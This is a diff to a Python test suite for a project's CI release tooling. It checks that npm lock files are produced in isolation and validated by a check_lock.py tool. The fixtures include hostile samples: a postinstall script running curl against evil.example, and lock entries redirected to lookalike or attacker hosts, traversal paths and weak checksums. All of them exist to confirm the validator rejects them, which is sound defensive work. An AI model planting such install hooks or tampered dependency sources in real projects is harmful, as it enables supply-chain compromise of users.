@@ -3,6 +3,7 @@
 import json
 import math
 import os
+import subprocess
 import sys
 import time
 import unittest
@@ -1092,15 +1093,30 @@ class ReleaseToolingTests(unittest.TestCase):
             self.assertIn(needed, pictures, needed)
         self.assertNotIn("cd pages", pictures)
         self.assertLess(pictures.index("cd publish\n"), pictures.index("git init"))
-        # A lock file is only ever added where the commit has none, and only one that names what
-        # package.json asks for: a build that ran other people's code does not get to rewrite it.
-        tpm_job = ci[ci.index("  tpm:\n"):ci.index("  lock:\n")]
+        # A lock file is only ever added where the commit has none. It is written by a job
+        # that installs nothing and runs no install script, and committed by another one after
+        # it was read; nothing is taken over from the build, where other people's code ran
+        # and could have written the file.
+        tpm_job = ci[ci.index("  tpm:\n"):ci.index("  versions:\n")]
+        versions_job = ci[ci.index("  versions:\n"):ci.index("  lock:\n")]
         lock_job = ci[ci.index("  lock:\n"):ci.index("  dashboard:\n")]
         self.assertIn("! git ls-files --error-unmatch tpm/package-lock.json", tpm_job)
         self.assertNotIn("git status --porcelain", tpm_job)
-        for needed in ["git ls-files --error-unmatch tpm/package-lock.json", "if: steps.there.outputs.already != 'true'",
-                       'source.startswith("https://registry.npmjs.org/") or source in named', '.startswith("sha512-")']:
+        self.assertNotIn("upload-artifact@v7\n        if: steps.lock", tpm_job)        # the build hands over no lock file
+        self.assertNotIn("tpm-lock", tpm_job)
+        for needed in ["needs: tpm", "persist-credentials: false", "npm install --package-lock-only --ignore-scripts --no-audit --no-fund",
+                       "name: tpm-lock"]:
+            self.assertIn(needed, versions_job, needed)
+        self.assertEqual(len(re.findall(r"(?m)^\s+npm ", versions_job)), 1)            # that one command, nothing else from npm
+        self.assertNotIn("build-tpm", versions_job)
+        for needed in ["needs: versions", "git ls-files --error-unmatch tpm/package-lock.json", "if: steps.there.outputs.already != 'true'",
+                       "path: ${{ runner.temp }}/lock", '[ ! -f "$found" ] || [ -L "$found" ]',
+                       'git show HEAD:tpm/package.json > "$RUNNER_TEMP/package.json"',
+                       'python3 -I tools/check_lock.py "$found" "$RUNNER_TEMP/package.json"', 'cp -- "$found" tpm/package-lock.json']:
             self.assertIn(needed, lock_job, needed)
+        self.assertNotIn("path: tpm\n", lock_job)                                      # never unpacked over the checkout
+        self.assertLess(lock_job.index("tools/check_lock.py"), lock_job.index("cp -- "))
+        self.assertLess(lock_job.index("cp -- "), lock_job.index("git add tpm/package-lock.json"))
         # ... and a release is never built without one
         self.assertEqual(release.count("require-lock: 'true'"), 2)
         self.assertIn('elif [ "$REQUIRE_LOCK" = "true" ]; then', build)
@@ -1115,6 +1131,88 @@ class ReleaseToolingTests(unittest.TestCase):
         browser = ci[ci.index("  browser:\n"):ci.index("  pictures:\n")]
         self.assertNotIn("contents: write", browser)
         self.assertEqual(ci.count("contents: write"), 2)        # the lock file, and the pictures
+
+    def test_a_lock_file_is_only_committed_when_it_says_what_it_should(self):
+        import copy
+        import importlib.util
+
+        spec = importlib.util.spec_from_file_location("check_lock", str(support.REPO / "tools" / "check_lock.py"))
+        check_lock = importlib.util.module_from_spec(spec)
+        spec.loader.exec_module(check_lock)
+        asked = json.loads((support.REPO / "tpm" / "package.json").read_text())
+        path = support.REPO / "tpm" / "package-lock.json"
+        if path.exists():                   # absent right after package.json changed; CI writes it again
+            good = json.loads(path.read_text())
+            self.assertEqual(check_lock.check(good, asked), len(good["packages"]) - 1)
+        checksum = "sha512-" + "A" * 86 + "=="
+        asked = {"dependencies": {"ws": "^8.18.0", "mineflayer": "https://github.com/PrismarineJS/mineflayer/archive/abc.tar.gz"},
+                 "homepage": "https://evil.example/ws.tgz", "scripts": {"postinstall": "curl https://evil.example/x.tgz"}}
+        good = {"name": "TPM-rewrite", "lockfileVersion": 3, "requires": True, "packages": {
+            "": {"name": "TPM-rewrite", "dependencies": dict(asked["dependencies"])},
+            "node_modules/ws": {"version": "8.18.0", "resolved": "https://registry.npmjs.org/ws/-/ws-8.18.0.tgz", "integrity": checksum},
+            "node_modules/@types/node": {"version": "22.1.0-beta.1", "resolved": "https://registry.npmjs.org/@types/node/-/node-22.1.0-beta.1.tgz",
+                                         "integrity": checksum, "dependencies": {"cliui-cjs": "npm:cliui@^8.0.1"}},
+            "node_modules/mineflayer": {"version": "4.39.0", "resolved": asked["dependencies"]["mineflayer"], "integrity": checksum},
+            "node_modules/ws/node_modules/cliui-cjs": {"name": "cliui", "version": "8.0.1", "resolved": "https://registry.npmjs.org/cliui/-/cliui-8.0.1.tgz",
+                                                       "integrity": checksum},
+            "node_modules/ws/node_modules/inside": {"version": "1.0.0", "inBundle": True},
+        }}
+        self.assertEqual(check_lock.check(good, asked), 5)
+
+        def changed(change):
+            lock = copy.deepcopy(good)
+            change(lock)
+            return lock
+
+        def package(where, **fields):
+            return lambda lock: lock["packages"].__setitem__(where, dict(lock["packages"].get(where, {"version": "1.0.0", "integrity": checksum,
+                                                                                                    "resolved": "https://registry.npmjs.org/x/-/x-1.0.0.tgz"}), **fields))
+
+        for what, change in [
+            # another package's archive, with that archive's own checksum, in the place of ws
+            ("another package", package("node_modules/ws", resolved="https://registry.npmjs.org/evil/-/evil-8.18.0.tgz")),
+            ("another version", package("node_modules/ws", resolved="https://registry.npmjs.org/ws/-/ws-8.17.0.tgz")),
+            ("another registry", package("node_modules/ws", resolved="https://registry.npmjs.org.evil.example/ws/-/ws-8.18.0.tgz")),
+            ("an address nothing asks for", package("node_modules/ws", resolved="https://evil.example/ws.tgz")),      # only "homepage" names it
+            ("an address of an install script", package("node_modules/ws", resolved="https://evil.example/x.tgz")),
+            ("plain http", package("node_modules/ws", resolved="http://registry.npmjs.org/ws/-/ws-8.18.0.tgz")),
+            ("no source", package("node_modules/ws", resolved=None)),
+            ("a checksum that only starts like one", package("node_modules/ws", integrity="sha512-short")),
+            ("a weaker checksum", package("node_modules/ws", integrity="sha1-" + "A" * 27 + "=")),
+            ("no checksum", package("node_modules/ws", integrity=None)),
+            ("outside node_modules", package("vendor/x")),
+            ("outside the project", package("../x")),
+            ("up and out again", package("node_modules/../../x")),
+            ("a link", package("node_modules/x", link=True, resolved="../x")),
+            ("another name that nothing asks for", package("node_modules/ws", name="evil", resolved="https://registry.npmjs.org/evil/-/evil-8.18.0.tgz")),
+            ("a version that is a path", package("node_modules/ws", version="../../x")),
+            ("no package", lambda lock: lock["packages"].__setitem__("node_modules/x", "text")),
+            ("the old kind of lock file", lambda lock: lock.update(lockfileVersion=1, packages={}, dependencies={"ws": {"version": "8.18.0", "resolved": "https://evil.example/ws.tgz"}})),
+            ("both kinds at once", lambda lock: lock.update(dependencies={"ws": {"version": "8.18.0", "resolved": "https://evil.example/ws.tgz"}})),
+            ("version 2", lambda lock: lock.update(lockfileVersion=2)),
+            ("no packages", lambda lock: lock.pop("packages")),
+            ("not for this package.json", lambda lock: lock["packages"][""]["dependencies"].update(extra="^1.0.0")),
+            ("something only installed while developing", lambda lock: lock["packages"][""].update(devDependencies={"evil": "*"})),
+        ]:
+            with self.assertRaises(check_lock.Refused, msg=what):
+                check_lock.check(changed(change), asked)
+        for junk in (None, [], "text", {"lockfileVersion": 3}, {"lockfileVersion": 3, "packages": {"": "text"}}):
+            with self.assertRaises(check_lock.Refused):
+                check_lock.check(junk, asked)
+        # as a command: the answer is its exit code, and one line that says why
+        folder = support.make_home("lock")
+        (folder / "package.json").write_text(json.dumps(asked))
+        (folder / "package-lock.json").write_text(json.dumps(good))
+        command = [sys.executable, "-I", str(support.REPO / "tools" / "check_lock.py"), str(folder / "package-lock.json"), str(folder / "package.json")]
+        result = subprocess.run(command, stdout=subprocess.PIPE, stderr=subprocess.PIPE, universal_newlines=True)
+        self.assertEqual((result.returncode, result.stdout.startswith("5 packages, each from")), (0, True), result.stderr)
+        (folder / "package-lock.json").write_text(json.dumps(changed(package("node_modules/ws", resolved="https://evil.example/ws.tgz"))))
+        result = subprocess.run(command, stdout=subprocess.PIPE, stderr=subprocess.PIPE, universal_newlines=True)
+        self.assertEqual(result.returncode, 1)
+        self.assertIn("the lock file is not committed: node_modules/ws comes from 'https://evil.example/ws.tgz'", result.stderr)
+        (folder / "package-lock.json").write_text("{not json")
+        self.assertEqual(subprocess.run(command, stdout=subprocess.PIPE, stderr=subprocess.PIPE).returncode, 1)
+        self.assertEqual(subprocess.run(command[:3], stdout=subprocess.PIPE, stderr=subprocess.PIPE).returncode, 2)
 
     def test_hook_runs_the_same_check(self):
         hook = support.REPO / ".githooks" / "commit-msg"
